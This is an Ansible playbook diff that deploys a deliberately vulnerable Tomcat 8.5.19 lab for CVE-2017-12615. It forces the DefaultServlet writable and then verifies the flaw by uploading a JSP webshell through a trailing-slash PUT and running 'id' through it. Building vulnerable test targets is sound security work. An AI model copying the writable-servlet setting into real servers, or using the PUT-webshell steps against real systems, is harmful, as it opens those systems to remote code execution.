@@ -1,0 +1,248 @@
+---
+# Native (no-Docker) install + deploy of an intentionally vulnerable Apache Tomcat
+# {{ tomcat_version }} (CVE-2017-12615: arbitrary JSP upload via HTTP PUT → RCE).
+# Native equivalent of Vulhub's tomcat/CVE-2017-12615 container
+# (vulhub/tomcat:8.5.19 with readonly=false forced on the DefaultServlet).
+#
+# The vulnerability is a two-part config/version condition: (1) the DefaultServlet
+# is made writable (readonly=false in conf/web.xml), enabling HTTP PUT, and (2)
+# this Tomcat line still lets a `.jsp` name slip past the write-suffix filter when
+# the request path carries a trailing slash. An attacker PUTs a JSP webshell, then
+# GETs it — Jasper compiles and runs it, giving RCE as the `tomcat` account.
+
+# ---------------------------------------------------------------------------
+# Java runtime + fetch tools
+# ---------------------------------------------------------------------------
+- name: Install the JRE/JDK and fetch tools
+  become: true
+  ansible.builtin.apt:
+    name:
+      - openjdk-11-jdk-headless
+      - wget
+      - tar
+      - curl
+    state: present
+    update_cache: true
+
+- name: Discover JAVA_HOME from the installed java
+  ansible.builtin.command:
+    cmd: bash -c "dirname $(dirname $(readlink -f $(command -v java)))"
+  register: java_home_cmd
+  changed_when: false
+
+- name: Record JAVA_HOME
+  ansible.builtin.set_fact:
+    java_home: "{{ java_home_cmd.stdout }}"
+
+# ---------------------------------------------------------------------------
+# Service account
+# ---------------------------------------------------------------------------
+- name: Create the unprivileged tomcat system user
+  become: true
+  ansible.builtin.user:
+    name: "{{ tomcat_user }}"
+    system: true
+    shell: /usr/sbin/nologin
+    home: "{{ tomcat_home }}"
+    create_home: false
+
+# ---------------------------------------------------------------------------
+# Install Tomcat {{ tomcat_version }} from the Apache archive
+# ---------------------------------------------------------------------------
+- name: Check whether Tomcat is already installed
+  ansible.builtin.stat:
+    path: "{{ tomcat_home }}/bin/catalina.sh"
+  register: tomcat_installed
+
+- name: Ensure the source directory exists
+  become: true
+  ansible.builtin.file:
+    path: "{{ src_dir }}"
+    state: directory
+    mode: "0755"
+  when: not tomcat_installed.stat.exists
+
+- name: Download the Tomcat {{ tomcat_version }} tarball
+  become: true
+  ansible.builtin.get_url:
+    url: "{{ tomcat_src_url }}"
+    dest: "{{ src_dir }}/apache-tomcat-{{ tomcat_version }}.tar.gz"
+    mode: "0644"
+  when: not tomcat_installed.stat.exists
+
+- name: Unpack the Tomcat tarball
+  become: true
+  ansible.builtin.unarchive:
+    src: "{{ src_dir }}/apache-tomcat-{{ tomcat_version }}.tar.gz"
+    dest: "{{ src_dir }}"
+    remote_src: true
+    creates: "{{ src_dir }}/apache-tomcat-{{ tomcat_version }}/bin/catalina.sh"
+  when: not tomcat_installed.stat.exists
+
+- name: Ensure the install directory exists
+  become: true
+  ansible.builtin.file:
+    path: "{{ tomcat_home }}"
+    state: directory
+    mode: "0755"
+  when: not tomcat_installed.stat.exists
+
+- name: Move the unpacked Tomcat into place
+  become: true
+  ansible.builtin.command:
+    cmd: "cp -a {{ src_dir }}/apache-tomcat-{{ tomcat_version }}/. {{ tomcat_home }}/"
+    creates: "{{ tomcat_home }}/bin/catalina.sh"
+  when: not tomcat_installed.stat.exists
+
+# ---------------------------------------------------------------------------
+# Assert the installed Tomcat is ACTUALLY the vulnerable 8.5.19 line
+# (version-pin rule, ADR 0001 §4). version.sh runs catalina.sh version, which
+# prints "Server version: Apache Tomcat/8.5.19".
+# ---------------------------------------------------------------------------
+- name: Read the installed Tomcat version
+  become: true
+  ansible.builtin.command:
+    cmd: "{{ tomcat_home }}/bin/version.sh"
+  environment:
+    JAVA_HOME: "{{ java_home }}"
+  register: tomcat_version_out
+  changed_when: false
+
+- name: Fail if the installed Tomcat is not {{ tomcat_version }}
+  ansible.builtin.assert:
+    that:
+      - "'Apache Tomcat/' + tomcat_version in tomcat_version_out.stdout"
+    fail_msg: >-
+      Installed Tomcat is not {{ tomcat_version }} (got: {{ tomcat_version_out.stdout_lines }}).
+      The trailing-slash JSP-PUT bypass is fixed in later 8.5.x lines, so pin 8.5.19.
+    success_msg: "Confirmed: Apache Tomcat {{ tomcat_version }} is installed."
+
+# ---------------------------------------------------------------------------
+# The vulnerability: make the DefaultServlet writable (readonly=false). This is
+# the single edit Vulhub's Dockerfile applies — insert the readonly init-param
+# just before the DefaultServlet's <load-on-startup>1</load-on-startup> line.
+# (The JspServlet uses load-on-startup 3, so the "1" match is unique to the
+# DefaultServlet.) Guarded so re-runs do not insert it twice.
+# ---------------------------------------------------------------------------
+- name: Check whether readonly=false is already set on the DefaultServlet
+  become: true
+  ansible.builtin.command:
+    cmd: "grep -c '<param-name>readonly</param-name>' {{ tomcat_home }}/conf/web.xml"
+  register: readonly_present
+  changed_when: false
+  failed_when: false
+
+- name: Insert readonly=false into the DefaultServlet (enables PUT — the vuln)
+  become: true
+  ansible.builtin.replace:
+    path: "{{ tomcat_home }}/conf/web.xml"
+    regexp: '(\n(\s*)<load-on-startup>1</load-on-startup>)'
+    replace: '\n\2{{ readonly_init_param }}\1'
+  when: readonly_present.stdout | int == 0
+  notify: restart tomcat-vuln
+
+# ---------------------------------------------------------------------------
+# Ownership + systemd unit
+# ---------------------------------------------------------------------------
+- name: Give the tomcat user ownership of the install
+  become: true
+  ansible.builtin.file:
+    path: "{{ tomcat_home }}"
+    owner: "{{ tomcat_user }}"
+    group: "{{ tomcat_user }}"
+    recurse: true
+
+- name: Install the tomcat-vuln systemd unit
+  become: true
+  ansible.builtin.template:
+    src: tomcat-vuln.service.j2
+    dest: /etc/systemd/system/tomcat-vuln.service
+    mode: "0644"
+  notify: restart tomcat-vuln
+
+# Reload units + enable, but do NOT start here — the restart handler below is
+# the single thing that brings Tomcat up. Starting here as well would race the
+# handler's restart (two JVMs → BindException on 8080/8005).
+- name: Reload systemd and enable tomcat-vuln
+  become: true
+  ansible.builtin.systemd:
+    name: tomcat-vuln.service
+    enabled: true
+    daemon_reload: true
+
+# Fire the restart handler now (config/unit changes queued it). On a fresh
+# deploy the unit is inactive, so "restarted" simply starts it once.
+- name: Bring Tomcat up before verifying
+  ansible.builtin.meta: flush_handlers
+
+# Idempotent safety net: on a re-run where nothing changed (so no handler
+# fired), make sure the service is running. `state: started` is a no-op when it
+# is already active/activating, so this never races a second JVM.
+- name: Ensure tomcat-vuln is running
+  become: true
+  ansible.builtin.systemd:
+    name: tomcat-vuln.service
+    state: started
+
+- name: Wait for Tomcat to answer on :{{ listen_port }}
+  ansible.builtin.uri:
+    url: "http://127.0.0.1:{{ listen_port }}/"
+    status_code: 200
+  register: tomcat_up
+  retries: 30
+  delay: 2
+  until: tomcat_up.status == 200
+
+# ---------------------------------------------------------------------------
+# Ground-truth check: fire the real CVE-2017-12615 exploit at deploy time.
+# PUT the JSP webshell with a trailing slash (the suffix-filter bypass), then GET
+# it with ?cmd=id. A vulnerable server writes and executes the JSP → `uid=`.
+# ---------------------------------------------------------------------------
+- name: Upload the JSP webshell via PUT (trailing-slash bypass)
+  become: true
+  ansible.builtin.command:
+    argv:
+      - curl
+      - -s
+      - -o
+      - /dev/null
+      - -w
+      - "%{http_code}"
+      - --max-time
+      - "25"
+      - -X
+      - PUT
+      - --data-binary
+      - "{{ webshell_jsp }}"
+      - "http://127.0.0.1:{{ listen_port }}/{{ webshell_name }}/"
+  register: put_result
+  changed_when: false
+
+- name: Trigger the uploaded webshell to run `id` (ground-truth RCE proof)
+  become: true
+  ansible.builtin.command:
+    argv:
+      - curl
+      - -s
+      - --max-time
+      - "25"
+      - "http://127.0.0.1:{{ listen_port }}/{{ webshell_name }}?cmd=id"
+  register: cve_check
+  changed_when: false
+  failed_when: false
+
+- name: Assert the RCE returned command output (uid=...)
+  ansible.builtin.assert:
+    that:
+      - "'uid=' in cve_check.stdout"
+    success_msg: >-
+      Confirmed: Tomcat {{ tomcat_version }} CVE-2017-12615 RCE is live on :{{ listen_port }}
+      (PUT {{ webshell_name }} HTTP {{ put_result.stdout }}, then GET ?cmd=id executed `id`).
+    fail_msg: >-
+      Expected `uid=` from the uploaded webshell but did not get it (PUT returned
+      HTTP {{ put_result.stdout }}). Suspect: readonly=false not applied, the trailing-slash
+      PUT was refused (405/409 → wrong Tomcat line), or Tomcat isn't serving on :{{ listen_port }}.
+
+- name: Show the RCE proof for the operator
+  ansible.builtin.debug:
+    var: cve_check.stdout_lines
